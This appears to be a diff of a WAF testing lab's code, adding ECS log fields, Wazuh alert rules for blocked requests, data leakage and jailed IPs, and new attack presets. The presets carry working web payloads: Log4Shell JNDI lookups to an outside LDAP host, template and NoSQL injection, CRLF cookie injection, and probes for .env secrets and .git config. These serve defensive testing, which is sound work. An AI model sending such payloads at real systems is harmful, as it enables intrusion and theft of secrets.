@@ -9,10 +9,11 @@ def to_ecs(e: dict) -> dict:
     return {
         "@timestamp": e["ts"],
         "event": {"id": e["id"], "kind": "alert" if e["verdict"] != "clean" else "event",
-                  "category": ["web", "intrusion_detection"], "type": ["access"], "action": e["verdict"],
+                  "category": ["web", "intrusion_detection"], "type": ["denied"] if e.get("action", "allowed") not in ("allowed", "honeypot") else ["access"],
+                  "action": e["verdict"], "outcome": "failure" if e.get("action", "allowed") not in ("allowed", "honeypot") else "success",
                   "severity": 10 if e.get("honeypot") else SEVERITY[e["verdict"]], "module": "waf", "dataset": "waf_lab.events",
                   "duration": int(e.get("latency_ms", 0) * 1_000_000)},
-        "observer": {"product": "WAF Lab", "vendor": "WAF Lab", "type": "waf", "mode": "log-only"},
+        "observer": {"product": "WAF Lab", "vendor": "WAF Lab", "type": "waf", "mode": e.get("mode", "detect")},
         "source": {"ip": e["client_ip"], "geo": {"country_iso_code": e.get("country"), "country_name": e.get("country_name")}},
         "http": {"request": {"id": e["id"], "method": e["method"], "body": {"content": (e.get("body") or "")[:1024]},
                              "referrer": e.get("headers", {}).get("referer")},
@@ -20,7 +21,10 @@ def to_ecs(e: dict) -> dict:
         "url": {"path": e["path"], "query": e.get("query") or None, "original": e["path"] + (f"?{e['query']}" if e.get("query") else "")},
         "user_agent": {"original": e.get("user_agent", "")},
         "rule": {"id": top.get("id"), "name": top.get("name"), "category": top.get("module"), "ruleset": "waf-lab-crs-style"},
-        "waf": {"site": e["site"], "verdict": e["verdict"], "anomaly_score": e["score"], "threshold": e["threshold"],
+        "waf": {"site": e["site"], "verdict": e["verdict"], "action": e.get("action", "allowed"), "mode": e.get("mode", "detect"),
+                "anomaly_score": e["score"], "threshold": e["threshold"], "enforced_score": e.get("enforced_score", e["score"]),
+                "outbound_score": e.get("outbound_score", 0), "outbound_rule_ids": ",".join(r["id"] for r in e.get("outbound_rules", [])),
+                "jailed": bool(e.get("jailed")), "jail_reason": e.get("jail_reason"),
                 "honeypot": bool(e.get("honeypot")), "honeypot_path": e.get("honeypot_path"),
                 "modules": ",".join(e.get("modules", [])), "tools": ",".join(e.get("tools", [])),
                 "rule_ids": ",".join(r["id"] for r in rules), "rule_names": " | ".join(r["name"] for r in rules),
@@ -127,6 +131,29 @@ WAZUH_RULES = """<!--
     <group>rate_limit,</group>
   </rule>
 
+  <rule id="100211" level="8">
+    <if_sid>100200</if_sid>
+    <field name="waf.action">^blocked</field>
+    <description>WAF Lab: request from $(source.ip) BLOCKED ($(waf.action)) on $(url.path)</description>
+    <mitre><id>T1190</id></mitre>
+    <group>waf_blocked,</group>
+  </rule>
+
+  <rule id="100212" level="12">
+    <if_sid>100200</if_sid>
+    <field name="waf.outbound_rule_ids">\w</field>
+    <description>WAF Lab: data leakage in response ($(waf.outbound_rule_ids)) to $(source.ip) - attack likely succeeded</description>
+    <mitre><id>T1005</id></mitre>
+    <group>waf_leakage,</group>
+  </rule>
+
+  <rule id="100213" level="9">
+    <if_sid>100200</if_sid>
+    <field name="waf.action">^jailed$</field>
+    <description>WAF Lab: jailed IP $(source.ip) still sending requests</description>
+    <group>waf_jail,</group>
+  </rule>
+
   <rule id="100210" level="13" frequency="5" timeframe="120">
     <if_matched_sid>100202</if_matched_sid>
     <same_field>source.ip</same_field>
@@ -138,7 +165,7 @@ WAZUH_RULES = """<!--
 </group>
 """
 
-WAZUH_LOCALFILE = """<!-- ossec.conf on the agent (self-hosted WAF, phase 3) -->
+WAZUH_LOCALFILE = """<!-- ossec.conf on the agent: tails the WAF's live event log (docker: ./data/logs/events.jsonl) -->
 <localfile>
   <log_format>json</log_format>
   <location>/var/log/waf-lab/events.jsonl</location>
@@ -173,6 +200,12 @@ PRESETS = [
     {"id": "hp-env", "category": "honeypot", "label": "Grab /.env secrets", "method": "GET", "path": "/.env", "query": "", "body": "", "ua": "Mozilla/5.0 (X11; Linux x86_64) gobuster/3.6"},
     {"id": "hp-wplogin", "category": "honeypot", "label": "WordPress brute force", "method": "POST", "path": "/wp-login.php", "query": "", "body": "log=admin&pwd=admin123", "ua": "WPScan v3.8.25 (https://wpscan.com/wordpress-security-scanner)"},
     {"id": "hp-git", "category": "honeypot", "label": "Leaked .git/config", "method": "GET", "path": "/.git/config", "query": "", "body": "", "ua": ""},
+    {"id": "inj-log4shell", "category": "injection", "label": "Log4Shell ${jndi:ldap}", "method": "GET", "path": "/search", "query": "q=${jndi:ldap://203.0.113.9:1389/a}", "body": "", "ua": "${jndi:ldap://203.0.113.9/ua}"},
+    {"id": "inj-ssti", "category": "injection", "label": "Template injection {{7*7}}", "method": "GET", "path": "/search", "query": "q={{7*7}}{{config.items()}}", "body": "", "ua": ""},
+    {"id": "inj-nosql", "category": "injection", "label": "NoSQL login bypass [$ne]", "method": "POST", "path": "/login", "query": "", "body": "username[$ne]=x&password[$ne]=x", "ua": ""},
+    {"id": "proto-trace", "category": "protocol", "label": "TRACE method (XST)", "method": "TRACE", "path": "/", "query": "", "body": "", "ua": ""},
+    {"id": "proto-crlf", "category": "protocol", "label": "CRLF header injection", "method": "GET", "path": "/search", "query": "q=x%0d%0aSet-Cookie:%20admin=1", "body": "", "ua": ""},
+    {"id": "proto-ext", "category": "protocol", "label": "Grab config.bak", "method": "GET", "path": "/config.php.bak", "query": "", "body": "", "ua": ""},
     {"id": "clean-browse", "category": "clean", "label": "Normal product search", "method": "GET", "path": "/search", "query": "q=drill", "body": "", "ua": ""},
 ]
 
